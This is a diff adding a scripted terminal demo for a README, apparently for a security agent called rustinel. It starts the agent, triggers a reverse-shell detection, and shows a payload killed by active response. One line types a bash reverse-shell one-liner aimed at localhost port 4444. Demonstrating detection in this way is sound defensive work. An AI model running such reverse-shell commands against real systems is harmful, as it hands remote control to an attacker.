@@ -1,0 +1,18 @@
+# README and docs home: a reverse shell detected, then a payload killed by active response.
+pane 84 13 rustinel :: bash
+pane 84 7 another terminal :: bash
+sleep 1
+0 type sudo ./rustinel run
+0 wait Agent ready
+sleep 1
+show as-is
+sleep 0.8
+1 type bash -c 'bash -i >& /dev/tcp/127.0.0.1/4444 0>&1'
+0 wait Detection triggered.*Reverse Shell
+sleep 2.2
+1 type /tmp/payload 1h
+1 wait Killed
+sleep 2.5
+hide
+0 key c
+0 wait Shutdown complete
